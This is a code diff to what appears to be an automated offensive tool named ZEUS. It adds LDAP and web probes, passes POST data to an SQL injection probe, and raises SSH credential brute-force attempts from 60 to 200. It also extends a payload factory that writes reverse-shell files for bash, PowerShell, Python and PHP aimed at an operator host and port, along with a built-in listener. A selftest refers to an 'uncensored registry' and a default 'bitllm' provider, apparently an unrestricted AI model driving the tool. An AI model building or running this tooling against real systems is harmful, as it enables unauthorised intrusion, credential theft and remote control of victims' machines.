+            port = int(opt("-p") or 389)
+            host = raw
+            if "://" in raw:
+                parsed = urlparse(raw)
+                host = parsed.hostname or ""
+                port = parsed.port or port
+            if not host:
+                return None
+            return ldap_anon(host, port)
+        if tool == "zeus-web-surface":
+            url = (opt("-u") or opt("-h")
+                   or next((a for a in argv if a.startswith("http")), ""))
+            return web_surface_probe(url) if url else None
         if tool in ("whatweb", "nikto"):
             url = (opt("-h") or opt("-u")
                    or next((a for a in argv if a.startswith("http")), ""))
@@ -3422,7 +3957,7 @@ class Executor:
             return content_scan(url, wl) if url else None
         if tool == "sqlmap":
             url = opt("-u")
-            return sqli_probe(url) if url else None
+            return sqli_probe(url, data=opt("--data")) if url else None
         if tool == "redis-cli":
             return redis_ping(opt("-h", "127.0.0.1"), int(opt("-p", "6379") or 6379))
         if tool == "smbclient":
@@ -3440,7 +3975,7 @@ class Executor:
             users = Path(opt("-L") or str(DEFAULT_USERS))
             passes = Path(opt("-P") or str(DEFAULT_PASSES))
             if service == "ssh":
-                return ssh_cred_brute(host, port, users, passes, max_tries=60,
+                return ssh_cred_brute(host, port, users, passes, max_tries=200,
                                       single_user=opt("-l"),
                                       single_pass=opt("-p") or "")
             if not port or service not in ("ftp", "http", "https", "http-alt"):
@@ -3467,12 +4002,9 @@ class Executor:
                         return "hit", conf
                 except re.error:
                     pass
-        # Generic heuristics only for tasks without a dedicated verdict pattern;
-        # otherwise phrases like "0 valid password found" or "No match found"
-        # would turn a clean negative into a hit.
-        if not matched and re.search(r"\b(successfully|valid|found|open|vulnerable)\b",
-                                    out, re.I):
-            return "hit", 0.55
+        # No keyword heuristic for unmatched tasks: words like "found" appear in
+        # clean negatives ("no hidden paths found", "0 valid password found")
+        # and used to turn them into hits. Unmatched tasks are only done/fail.
         no_match = (task.kind == "hydra" and
                     re.search(r"\b0 valid password", out, re.I))
         return ("done" if rc == 0 or no_match else "fail"), 0.15
@@ -3752,6 +4284,17 @@ class PayloadFactory:
             raw = SHELLS["bash-b64"].replace("__B64__", base64.b64encode(inner.encode()).decode())
         return IdentityScrub.scrub(raw)
 
+    @staticmethod
+    def extension(kind: str) -> str:
+        """Suffix matching the payload's actual interpreter."""
+        if kind == "powershell":
+            return ".ps1"
+        if kind == "python3":
+            return ".py"
+        if kind == "php":
+            return ".php"
+        return ".sh"
+
     def all(self) -> dict[str, str]:
         return {k: self.shell(k) for k in SHELLS}
 
@@ -3759,8 +4302,9 @@ class PayloadFactory:
         out = []
         target_dir = stage or PAYLOADS
         for k, v in self.all().items():
-            p = target_dir / (f"{secrets.token_hex(3)}.sh" if stage
-                              else f"shell_{k}_{self.lhost}_{self.lport}.sh")
+            ext = self.extension(k)
+            p = target_dir / (f"{secrets.token_hex(3)}{ext}" if stage
+                              else f"shell_{k}_{self.lhost}_{self.lport}{ext}")
             atomic_write(p, v + "\n")
             out.append(p)
         return out
@@ -3769,7 +4313,9 @@ class PayloadFactory:
         lines = [f"# reverse shells -> {self.lhost}:{self.lport}", ""]
         for k, v in self.all().items():
             lines += [f"## {k}", v, ""]
-        lines += ["## listener", f"nc -lvp {self.lport}", ""]
+        lines += ["## listener",
+                  f"built-in: ZEUS native listener on port {self.lport} "
+                  f"(works without nc)", ""]
         return "\n".join(lines)
 
     def msfvenom(self, kind: str, encoder: bool = True) -> tuple[list[str], Path]:
@@ -4549,7 +5095,10 @@ def selftest() -> int:
         li = Listener("direct", op.wg, Bus())
         checks.append(("listener port random", li.port != 4444))
         d = li.stage(pf)
-        checks.append(("listener stage", len(list(Path(d).glob("*.sh"))) == len(SHELLS)))
+        staged = list(Path(d).iterdir())
+        checks.append(("listener stage", len(staged) == len(SHELLS)
+                       and all(p.is_file() for p in staged)
+                       and {"sh", "ps1", "py", "php"} <= {p.suffix.lstrip(".") for p in staged}))
 
         # ---- uncensored registry, approval gate, offline reflex -------------
         checks.append(("provider default bitllm", DEFAULT_PROVIDER == "bitllm"))
